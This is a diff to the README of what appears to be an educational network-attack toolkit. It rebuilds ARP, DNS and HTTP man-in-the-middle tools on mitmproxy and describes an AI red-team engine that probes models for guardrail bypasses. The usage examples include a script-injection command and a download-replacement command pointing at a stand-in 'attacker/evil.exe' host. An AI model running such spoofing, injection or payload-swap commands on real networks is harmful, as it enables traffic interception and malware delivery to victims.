@@ -47,13 +47,15 @@ attack as you use it.
 
 - **Rich TUI** — a menu-driven terminal interface; no flags to memorize.
 - **Scriptable CLI** — every tool also runs headless (`nethra scan ...`, `nethra redteam ...`).
-- **Six network tools**, modernized from the original project:
-  - ARP network scanner (with vendor lookup)
-  - HTTP packet sniffer *(fixed: now uses Scapy's native HTTP, not the dead `scapy_http`)*
-  - ARP spoofer (MITM)
-  - DNS spoofer *(fixed: the original had a string-vs-int bug that could silently no-op)*
-  - HTTP code injector
-  - File interceptor / download replacer
+- **Six network tools, now cross-platform** (Windows / macOS / Linux):
+  - ARP network scanner, with vendor lookup *(Scapy — needs root + a pcap driver)*
+  - HTTP(S) sniffer *(mitmproxy proxy — any OS; sees HTTPS with the CA trusted)*
+  - ARP spoofer / MITM *(Scapy — needs root + a pcap driver)*
+  - DNS spoofer — a rogue resolver *(dnslib — any OS; binding :53 needs root)*
+  - HTTP code injector *(mitmproxy — any OS)*
+  - File interceptor / download replacer *(mitmproxy — any OS)*
+  - *The old Linux-only NetfilterQueue + iptables MITM tools were rebuilt on
+    [mitmproxy](https://mitmproxy.org) so they run everywhere.*
 - **AI red-team engine** — canary-based, auditable verdicts; Markdown report export.
 - **LLM-as-judge scoring** — guardrail-bypass probes are graded by a second model
   that decides whether the target actually complied, instead of brittle keyword
@@ -77,7 +79,7 @@ pip install -e .            # core: Rich TUI, Learn mode, scanner
 Optional extras:
 
 ```bash
-pip install -e ".[linux]"   # NetfilterQueue — DNS spoof / injector / interceptor (Linux only)
+pip install -e ".[mitm]"    # mitmproxy + dnslib — the cross-platform MITM tools
 pip install -e ".[ai]"      # AI features (just `requests`; the client itself is stdlib-only)
 pip install -e ".[dev]"     # pytest, for running the test suite
 ```
@@ -103,9 +105,11 @@ Headless examples:
 
 ```bash
 nethra scan 192.168.1.0/24
-nethra sniff eth0 --i-am-authorized
+nethra sniff --port 8080 --i-am-authorized
 nethra arp 192.168.1.50 192.168.1.1 --i-am-authorized
-nethra dns example.com 10.0.0.5 --i-am-authorized         # Linux
+nethra inject --code '<script>alert(1)</script>' --port 8080 --i-am-authorized
+nethra intercept .exe http://attacker/evil.exe --port 8080 --i-am-authorized
+nethra dns example.com 10.0.0.5 --port 53 --i-am-authorized
 nethra redteam --model qwen3:8b --judge-model qwen3:14b --report report.md
 nethra benchmark --models qwen3:8b,qwen3:14b --judge-model qwen3:14b --report leaderboard.md
 ```
@@ -124,12 +128,16 @@ export NETHRA_MODEL=qwen3:8b
 | Tool | macOS | Windows | Linux |
 |------|:----:|:------:|:----:|
 | TUI · Learn · AI red-team | ✅ | ✅ | ✅ |
-| Network scanner · sniffer · ARP spoof | ✅¹ | ✅¹ | ✅¹ |
-| DNS spoof · code injector · file interceptor | ❌ | ❌ | ✅¹ |
+| HTTP(S) sniffer · injector · interceptor (proxy) | ✅ | ✅ | ✅ |
+| DNS spoofer (rogue resolver) | ✅² | ✅² | ✅² |
+| ARP scanner · ARP spoofer | ✅¹ | ✅¹ | ✅¹ |
 
-¹ needs root/Administrator (raw sockets). The NFQUEUE-based MITM tools use Linux
-`iptables` + `netfilter` and are intended for a **Kali VM**. `System check` in
-the menu reports exactly what your machine supports.
+¹ Raw-socket tools: need root/Administrator **and** a packet driver — Npcap on
+Windows, libpcap on macOS/Linux. This is inherent to L2 attacks on every OS.
+² The proxy tools need the victim pointed at Nethra's proxy (and the mitmproxy
+CA trusted for HTTPS); the DNS spoofer needs root/Admin only to bind port 53
+(use a high port to test unprivileged). `System check` in the menu reports what
+your machine supports.
 
 ---
 
@@ -197,7 +205,7 @@ nethra/
 │   ├── cli.py            # argparse entry point
 │   ├── ui.py             # Rich TUI
 │   ├── banner.py  console.py  authorization.py
-│   ├── tools/            # scanner, sniffer, arp_spoof, dns_spoof, code_injector, file_interceptor
+│   ├── tools/            # scanner, arp_spoof (Scapy); proxy, dns_spoof (mitmproxy/dnslib)
 │   ├── learn/            # offline lesson content
 │   └── ai/               # ollama_client, redteam engine, judge
 ├── tests/                # pytest suite (no network/model needed)
